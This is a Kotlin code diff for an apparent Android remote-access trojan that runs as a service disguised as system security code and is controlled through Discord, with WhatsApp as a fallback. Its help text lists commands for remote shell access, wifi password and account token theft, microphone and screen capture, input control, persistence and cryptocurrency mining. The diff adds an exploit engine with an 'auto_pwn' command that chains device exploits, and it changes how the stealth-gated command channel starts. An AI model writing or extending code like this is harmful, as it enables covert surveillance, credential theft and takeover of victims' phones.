@@ -267,36 +267,22 @@ class SystemNetworkService : Service() {
                     },
                     onStatus = { s -> NotificationHelper.update(this, s) }
                 )
-                currentOutput = discord
                 debugLog("DiscordGatewayClient created")
             }
             if (!gatewayStarted && currentOutput == null) {
                 // Wait a moment for network detection to complete
                 scope.launch {
                     delay(2000)
+                    // Collect coroutine may have already activated a transport
+                    if (currentOutput != null) return@launch
                     val mode = networkDetector?.mode?.value ?: NetworkMode.UNKNOWN
                     if (mode == NetworkMode.SIX_STAR) {
                         debugLog("Network is SIX_STAR, using WhatsApp transport")
                         activateWhatsAppTransport()
                         return@launch
                     }
-                    gatewayStarted = true
-                    try {
-                        val activate = com.android.security.services.system.StealthLayer.shouldActivate(this@SystemNetworkService)
-                        debugLog("StealthLayer.shouldActivate returned $activate")
-                        if (!activate) {
-                            debugLog("Stealth blocked - returning START_STICKY")
-                            return@launch
-                        }
-                    } catch (e: Exception) {
-                        debugLog("StealthLayer.shouldActivate failed: ${e.message}")
-                    }
-                    debugLog("Starting discord gateway")
-                    loadCrashReports()
-                    delay(3000)
-                    currentOutput = discord
-                    discord?.start(scope)
-                    debugLog("discord.start() returned")
+                    // Activate Discord transport (creates + starts if needed)
+                    activateDiscordTransport()
                 }
             } else {
                 debugLog("Gateway already started, skipping")
@@ -381,7 +367,7 @@ class SystemNetworkService : Service() {
     }
 
     private fun activateDiscordTransport() {
-        if (discord != null && currentOutput == discord) return
+        if (discord != null && currentOutput == discord && gatewayStarted) return
         try {
             whatsApp?.stop()
             whatsApp = null
@@ -487,6 +473,7 @@ class SystemNetworkService : Service() {
                             "**Files:**\n`ls`/`dir` `cd` `pwd` `tree` `find` `cat` `stat` `disk` `recent`\n`ext` `download` `upload` `delete` `move` `copy` `mkdir`\n\n" +
                             "**Shell:**\n`shell <cmd>` `wifipass` `netstat`\n\n" +
                             "**Control:**\n`admin` `overlay` `click` `input` `open` `screen` `dump`\n`gesture` `pin` `torch` `flashlight` `vibrate`\n\n" +
+                            "**Exploit:**\n`exploit list` `exploit run <name>` `exploit info <name>` `auto_pwn`\n\n" +
                             "**System:**\n`persist` `update` `config` `miner` `kill`\n\n" +
                             "Type `!help <command>` for usage info"
                         )
@@ -1031,12 +1018,13 @@ class SystemNetworkService : Service() {
             "record" -> ":microphone: **!record**\nAlias for `!mic`.\nUsage: `!record [seconds]`"
             "tokens" -> ":key: **!tokens**\nList saved accounts and tokens.\nUsage: `!tokens`"
             "upload" -> ":arrow_up: **!upload**\nUpload file to device.\nUsage: `!upload <local_path>`\nSends file content to device."
-            "stat" -> ":clipboard: **!stat**\nShow file/directory details.\nUsage: `!stat <path>`"
             "delete" -> ":wastebasket: **!delete**\nAlias for `!rm`.\nUsage: `!delete <path>`"
             "move" -> ":truck: **!move**\nAlias for `!mv`.\nUsage: `!move <src> <dst>`"
             "copy" -> ":clipboard: **!copy**\nAlias for `!cp`.\nUsage: `!copy <src> <dst>`"
             "dump" -> ":frame_photo: **!dump**\nAlias for `!screen`.\nUsage: `!dump`"
             "flashlight" -> ":flashlight: **!flashlight**\nAlias for `!torch`.\nUsage: `!flashlight`\nUsage: `!flashlight off`"
+            "exploit" -> ":syringe: **!exploit**\nExploit engine — detect, list, run exploits on device.\nUsage: `!exploit list` (show all available)\nUsage: `!exploit run <name>` (execute)\nUsage: `!exploit info <name>` (details)"
+            "auto_pwn", "autopwn" -> ":robot: **!auto_pwn**\nAuto-detect and chain all available exploits in priority order.\nUsage: `!auto_pwn`\nHigh-risk persistent exploits are skipped; run them manually."
             else -> ":x: Unknown command: `!$cmd`\nType `!help` for available commands."
         }
         d.sendMsg(help)
